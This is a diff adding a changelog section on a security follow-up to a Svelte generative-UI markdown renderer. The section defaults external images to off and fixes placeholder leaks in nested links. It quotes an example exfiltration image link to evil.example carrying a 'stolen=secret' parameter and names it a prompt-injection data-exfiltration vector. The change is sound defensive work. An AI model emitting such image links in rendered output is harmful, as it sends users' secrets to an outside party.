@@ -87,3 +87,16 @@ While integrating `https://github.com/asahfikir/svelte-genui` into a production 
 - **Verification**:
   - `svelte-genui`: `bun test` (**8 pass, 0 fail**, 35 assertions), `bun run check` (**0 errors and 0 warnings**), `bun run build:playground` succeeded cleanly.
   - `high-hrothgar`: `bun run check` (**0 errors and 0 warnings**), `bun test` (**19 pass, 0 fail**, 145 assertions).
+
+
+### Security & Nested-Placeholder Follow-Up (`allowImages` + Sentinel Order)
+- **Trigger**: Security testing from Qiscus dashboard integration caught two remaining issues in `renderMarkdown`:
+  1. External `![pixel](https://evil.example/p.png?stolen=secret)` rendered an `<img>` automatically, creating a prompt-injection data-exfiltration vector.
+  2. Linked images `[![a](https://.../i.png)](https://...)` leaked `\uE000T0\uE001` inside `<a>` because links and images shared one `T` token namespace restored without outer-to-inner ordering.
+- **Changes**:
+  - `@svelte-genui/core` (`packages/core/src/markdown.ts`): Added `AllowImagesPolicy` (`boolean | string[] | ((url: string) => boolean)`) and `RenderMarkdownOptions` (`allowImages`, defaulting to `false` so unallowed external images render safely as alt text without network requests). Split sentinel namespaces into `L` (links), `I` (images), and `C` (code spans), restored strictly outer-to-inner (`L -> I -> C`) so `[![a](...)](...)` and `` [`code`](...) `` render cleanly without placeholder leaks.
+  - `svelte-genui` (`context.ts`, `GenUIProvider.svelte`, `GenUIRenderer.svelte`, `MarkdownBlock.svelte`): Added `allowImages` prop/context propagation defaulting to `false`.
+  - Updated `README.md` and `packages/core/src/__tests__/core.test.ts`.
+- **Verification**:
+  - `svelte-genui`: `bun test` (**8 pass, 0 fail**, 43 assertions), `bun run check` (**0 errors and 0 warnings**), `bun run build:playground` succeeded (`✓ built in 3.17s`).
+  - `high-hrothgar`: `bun run check` (**0 errors and 0 warnings**), `bun test` (**19 pass, 0 fail**, 145 assertions).
